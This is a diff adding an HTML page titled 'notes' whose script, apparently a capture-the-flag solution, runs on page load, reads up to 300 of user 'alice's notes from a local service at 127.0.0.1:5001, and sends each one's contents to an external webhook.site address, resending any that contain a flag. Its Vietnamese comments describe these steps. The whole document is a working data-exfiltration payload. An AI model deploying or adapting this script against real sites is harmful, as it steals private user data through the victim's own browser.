@@ -1,0 +1,26 @@
+<!DOCTYPE html>
+<html>
+<head><title>notes</title></head>
+<body>
+<script>
+(async () => {
+  const webhook = "https://webhook.site/1da67e7e-8eed-46c5-af6e-d48053af0844";
+  for (let i = 0; i < 300; i++) {
+    try {
+      const t = await fetch(`http://127.0.0.1:5001/raw/alice/${i}?fmt=txt`).then(r => r.text());
+      if (t && t.trim().length > 0) {
+        // gửi mọi note có nội dung
+        await fetch(webhook + "?n=" + i + "&c=" + encodeURIComponent(t.slice(0, 2000)));
+        // nếu thấy flag thì gửi thêm lần nữa cho chắc
+        if (t.includes("idk{") || t.includes("flag{") || t.toLowerCase().includes("flag")) {
+          await fetch(webhook + "?FLAG=" + i + "&c=" + encodeURIComponent(t));
+        }
+      }
+    } catch (e) {}
+  }
+  // báo hiệu xong
+  await fetch(webhook + "?done=1");
+})();
+</script>
+</body>
+</html>
